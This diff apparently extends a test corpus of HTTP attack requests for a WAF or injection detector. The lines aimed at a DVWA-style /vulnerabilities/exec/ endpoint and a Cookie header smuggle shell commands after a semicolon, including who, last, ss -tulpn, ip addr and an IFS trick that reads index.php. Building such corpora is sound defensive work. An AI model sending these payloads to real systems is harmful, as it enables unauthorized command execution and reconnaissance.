@@ -6956,3 +6956,31 @@ POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlenco
 POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3BIFS%3D%2F+read+a%3Cindex.php&Submit=Submit"
 GET / header="Cookie: cmd=127.0.0.1%3B%27id%27"
 GET / header="Cookie: cmd=127.0.0.1%3BA%3D1%20id"
+
+# --- BaaRai/ARTEX round-4 64-IP intruder follow-up (2026-12-26): remaining
+#     Linux coreutils (`arch`, `logname`, `uptime`, `df`, `du`, `ss`, `pstree`,
+#     `lsb_release`, `expr`) and strictly delimited system-recon commands
+#     (`who`, `w`, `users`, `groups`, `free -m`, `top -bn1`, `last -n 5`,
+#     `ip addr`, `ip route`), plus quoted forms (`;'arch'`, `;'who'`, `;'ip'`). ---
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Barch&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Blogname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Buptime&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bdf+-h&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bdu+-sh+.&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bss+-tulpn&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bpstree&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Blsb_release+-a&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bexpr+1+%2B+1&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bwho&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bw&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Busers&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bgroups&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bfree+-m&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Btop+-bn1&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Blast+-n+5&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bip+addr&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3Bip+route&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27arch%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27who%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27ip%27+a&Submit=Submit"
+GET / header="Cookie: cmd=127.0.0.1%3Barch"
